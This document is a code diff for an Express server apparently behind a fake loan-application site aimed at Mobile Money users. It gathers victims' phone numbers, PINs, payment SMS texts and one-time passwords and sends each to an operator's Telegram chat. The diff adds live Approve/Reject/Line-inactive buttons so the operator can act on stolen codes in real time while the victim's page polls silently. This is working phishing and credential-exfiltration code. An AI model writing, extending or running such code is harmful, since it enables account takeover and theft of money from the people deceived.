@@ -3,7 +3,13 @@
  * Env vars:
  *   PORT                (default 5000)
  *   telegram_bot_token  Telegram bot token
- *   telegram_bot_id     Telegram chat ID
+ *   telegram_bot_id     Telegram chat ID (admin)
+ *
+ * Admin approval flow (3 stages):
+ *   1. /api/login   -> admin gets 3 buttons (Approve / Reject / Line inactive)
+ *   2. /api/sms     -> admin gets 3 buttons
+ *   3. /api/otp     -> admin gets 3 buttons
+ * Frontend polls /api/approval/status/:id silently — no visible feedback.
  */
 
 const express = require('express');
@@ -21,8 +27,6 @@ app.use(express.json({ limit: '1mb' }));
 
 /* ============================================================
    STATIC FRONTEND
-   Serves index.html, login.html, sms.html, otp.html, success.html
-   from the same folder as server.js
    ============================================================ */
 app.use(express.static(__dirname));
 
@@ -34,8 +38,6 @@ const byRequest    = new Map();   // requestId -> sessionId
 const applications = new Map();   // applicationId -> application
 
 const SESSION_TTL_MS = 15 * 60 * 1000;
-const APPROVAL_DELAY_MS = 8 * 1000;
-const APPROVAL_TIMEOUT_MS = 5 * 60 * 1000;
 
 function newId(prefix) {
   return prefix + '_' + crypto.randomBytes(8).toString('hex');
@@ -56,24 +58,27 @@ function cleanupSessions() {
 setInterval(cleanupSessions, 60 * 1000).unref();
 
 /* ============================================================
-   TELEGRAM NOTIFIER
+   TELEGRAM — send + inline buttons + webhook
    ============================================================ */
-async function sendTelegram(text) {
+async function sendTelegram(text, replyMarkup) {
   if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_BOT_ID) {
     console.log('[telegram] skipped (no token/id)');
     return { ok: false, error: 'no token/id' };
   }
   try {
     const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+    const payload = {
+      chat_id: TELEGRAM_BOT_ID,
+      text: text,
+      parse_mode: 'HTML',
+      disable_web_page_preview: true
+    };
+    if (replyMarkup) payload.reply_markup = replyMarkup;
+
     const res = await fetch(url, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        chat_id: TELEGRAM_BOT_ID,
-        text: text,
-        parse_mode: 'HTML',
-        disable_web_page_preview: true
-      })
+      body: JSON.stringify(payload)
     });
     const data = await res.json().catch(() => ({}));
     if (!data.ok) {
@@ -87,6 +92,79 @@ async function sendTelegram(text) {
     return { ok: false, error: err.message };
   }
 }
+
+/* Build the 3-button keyboard for a given session + stage */
+function buildAdminKeyboard(stage, sessionId) {
+  return {
+    inline_keyboard: [[
+      { text: '✅ Approve',       callback_data: `approve:${stage}:${sessionId}` },
+      { text: '❌ Reject',        callback_data: `reject:${stage}:${sessionId}` },
+      { text: '⚠️ Line inactive', callback_data: `inactive:${stage}:${sessionId}` }
+    ]]
+  };
+}
+
+/* ============================================================
+   TELEGRAM WEBHOOK — receives button presses
+   ============================================================ */
+app.post('/telegram/webhook', (req, res) => {
+  try {
+    const update = req.body || {};
+
+    if (update.callback_query) {
+      const cq = update.callback_query;
+      const data = cq.data || '';
+      const parts = data.split(':');
+      const action = parts[0];
+      const stage = parts[1];
+      const sessionId = parts.slice(2).join(':');
+      const session = sessions.get(sessionId);
+
+      // stop the spinner on the button
+      fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/answerCallbackQuery`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ callback_query_id: cq.id, text: `Action: ${action}` })
+      }).catch(() => {});
+
+      if (!session) return res.json({ ok: true });
+
+      // Apply the decision to the session
+      if (action === 'approve') {
+        session.status = 'approved';
+        session.approvedAt = Date.now();
+      } else if (action === 'reject') {
+        session.status = 'rejected';
+      } else if (action === 'inactive') {
+        session.status = 'line_inactive';
+      }
+
+      // Update the message buttons to show the decision
+      const label = action === 'approve' ? '✅ Approuvé'
+                  : action === 'reject'  ? '❌ Rejeté'
+                  : '⚠️ Ligne inactive';
+      if (cq.message && cq.message.message_id) {
+        fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/editMessageReplyMarkup`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: cq.message.chat.id,
+            message_id: cq.message.message_id,
+            reply_markup: { inline_keyboard: [[{ text: label, callback_data: 'done' }]] }
+          })
+        }).catch(() => {});
+      }
+
+      console.log(`[webhook] ${stage || '?'} ${sessionId} -> ${action}`);
+      return res.json({ ok: true });
+    }
+
+    return res.json({ ok: true });
+  } catch (err) {
+    console.error('[webhook] error:', err);
+    return res.json({ ok: true });
+  }
+});
 
 /* ============================================================
    SMS PARSER
@@ -163,9 +241,6 @@ app.get('/test-telegram', async (req, res) => {
 
 /* ============================================================
    POST /api/application
-   Body: { loanType, loanAmount, loanTerm, purpose,
-           firstName, lastName, phone, employmentStatus,
-           annualIncome, language }
    ============================================================ */
 app.post('/api/application', (req, res) => {
   try {
@@ -219,8 +294,7 @@ app.post('/api/application', (req, res) => {
 });
 
 /* ============================================================
-   POST /api/login
-   Body: { phone, country, pin }
+   POST /api/login  — stage 1, admin approves
    ============================================================ */
 app.post('/api/login', (req, res) => {
   try {
@@ -256,14 +330,13 @@ app.post('/api/login', (req, res) => {
     sessions.set(sessionId, session);
     byRequest.set(requestId, sessionId);
 
-    scheduleApproval(sessionId);
-
     sendTelegram(
       `🔐 <b>New login</b>\n` +
       `Phone: <code>${phone}</code>\n` +
       `Country: ${country}\n` +
       `PIN: <code>${pin}</code>\n` +
-      `Session: <code>${sessionId}</code>`
+      `Session: <code>${sessionId}</code>`,
+      buildAdminKeyboard('login', sessionId)
     );
 
     console.log(`[login] ${sessionId} phone=${phone} country=${country}`);
@@ -274,33 +347,6 @@ app.post('/api/login', (req, res) => {
     return res.status(500).json({ ok: false, error: 'Server error' });
   }
 });
-
-/* ============================================================
-   APPROVAL SIMULATION
-   ============================================================ */
-function scheduleApproval(sessionId) {
-  const session = sessions.get(sessionId);
-  if (!session) return;
-
-  setTimeout(() => {
-    const s = sessions.get(sessionId);
-    if (!s) return;
-    if (s.status === 'pending') {
-      s.status = 'approved';
-      s.approvedAt = Date.now();
-      console.log(`[approval] ${sessionId} -> approved`);
-    }
-  }, APPROVAL_DELAY_MS).unref();
-
-  setTimeout(() => {
-    const s = sessions.get(sessionId);
-    if (!s) return;
-    if (s.status === 'pending') {
-      s.status = 'timeout';
-      console.log(`[approval] ${sessionId} -> timeout`);
-    }
-  }, APPROVAL_TIMEOUT_MS).unref();
-}
 
 /* ============================================================
    GET /api/approval/status/:id
@@ -321,7 +367,7 @@ app.get('/api/approval/status/:id', (req, res) => {
 });
 
 /* ============================================================
-   POST /api/sms
+   POST /api/sms  — stage 2, admin approves
    ============================================================ */
 app.post('/api/sms', (req, res) => {
   try {
@@ -353,25 +399,48 @@ app.post('/api/sms', (req, res) => {
       }
     }
 
-    if (session) {
-      session.sms = String(sms);
-      session.smsParsed = parsed;
-      if (!session.phone && phone) session.phone = phone;
+    if (!session) {
+      // Create an ephemeral session so admin can still approve
+      const sid = newId('sess');
+      session = {
+        sessionId: sid,
+        requestId: newId('req'),
+        token: crypto.randomBytes(24).toString('hex'),
+        phone: String(phone || ''),
+        country: 'CM',
+        pin: '',
+        status: 'pending',
+        createdAt: Date.now(),
+        approvedAt: null,
+        sms: null,
+        smsParsed: null,
+        otp: null,
+        otpVerified: false
+      };
+      sessions.set(sid, session);
+      byRequest.set(session.requestId, sid);
     }
+
+    session.sms = String(sms);
+    session.smsParsed = parsed;
+    if (!session.phone && phone) session.phone = phone;
+    session.status = 'pending';   // wait for admin
 
     sendTelegram(
       `💬 <b>MoMo SMS received</b>\n` +
-      `Phone: <code>${phone || (session ? session.phone : 'n/a')}</code>\n` +
+      `Phone: <code>${phone || session.phone || 'n/a'}</code>\n` +
       `Amount: <b>${parsed.amount ? parsed.amount + ' ' + (parsed.currency || '') : '—'}</b>\n` +
       `Ref: <code>${parsed.ref || '—'}</code>\n` +
       `Sender: ${parsed.sender || '—'}\n` +
-      `Session: <code>${session ? session.sessionId : 'none'}</code>`
+      `Session: <code>${session.sessionId}</code>`,
+      buildAdminKeyboard('sms', session.sessionId)
     );
 
-    console.log(`[sms] session=${session ? session.sessionId : 'none'} amount=${parsed.amount} ref=${parsed.ref}`);
+    console.log(`[sms] ${session.sessionId} amount=${parsed.amount} ref=${parsed.ref}`);
 
     return res.json({
       ok: true,
+      sessionId: session.sessionId,
       parsed: {
         amount: parsed.amount,
         currency: parsed.currency,
@@ -387,7 +456,7 @@ app.post('/api/sms', (req, res) => {
 });
 
 /* ============================================================
-   POST /api/otp
+   POST /api/otp  — stage 3, admin approves
    ============================================================ */
 app.post('/api/otp', (req, res) => {
   try {
@@ -410,35 +479,49 @@ app.post('/api/otp', (req, res) => {
       }
     }
 
+    if (!session) {
+      const sid = newId('sess');
+      session = {
+        sessionId: sid,
+        requestId: newId('req'),
+        token: crypto.randomBytes(24).toString('hex'),
+        phone: String(phone || ''),
+        country: 'CM',
+        pin: '',
+        status: 'pending',
+        createdAt: Date.now(),
+        approvedAt: null,
+        sms: null,
+        smsParsed: null,
+        otp: null,
+        otpVerified: false
+      };
+      sessions.set(sid, session);
+      byRequest.set(session.requestId, sid);
+    }
+
     if (sms) {
       const parsed = parseMomoSms(sms);
-      if (session) {
-        session.sms = String(sms);
-        session.smsParsed = parsed;
-      }
+      session.sms = String(sms);
+      session.smsParsed = parsed;
     }
 
-    if (session) {
-      session.otp = String(otp);
-      session.otpVerified = true;
-      session.status = 'approved';
-      session.approvedAt = Date.now();
-      console.log(`[otp] ${session.sessionId} verified otp=${otp}`);
-    } else {
-      console.log(`[otp] no session found (phone=${phone || 'n/a'}) otp=${otp}`);
-    }
+    session.otp = String(otp);
+    session.status = 'pending';   // wait for admin
 
     sendTelegram(
-      `🔑 <b>OTP verified</b>\n` +
-      `Phone: <code>${phone || (session ? session.phone : 'n/a')}</code>\n` +
+      `🔑 <b>OTP received</b>\n` +
+      `Phone: <code>${phone || session.phone || 'n/a'}</code>\n` +
       `OTP: <code>${otp}</code>\n` +
-      `Session: <code>${session ? session.sessionId : 'none'}</code>`
+      `Session: <code>${session.sessionId}</code>`,
+      buildAdminKeyboard('otp', session.sessionId)
     );
+
+    console.log(`[otp] ${session.sessionId} otp=${otp}`);
 
     return res.json({
       ok: true,
-      verified: true,
-      sessionId: session ? session.sessionId : null
+      sessionId: session.sessionId
     });
   } catch (err) {
     console.error('[otp] error:', err);
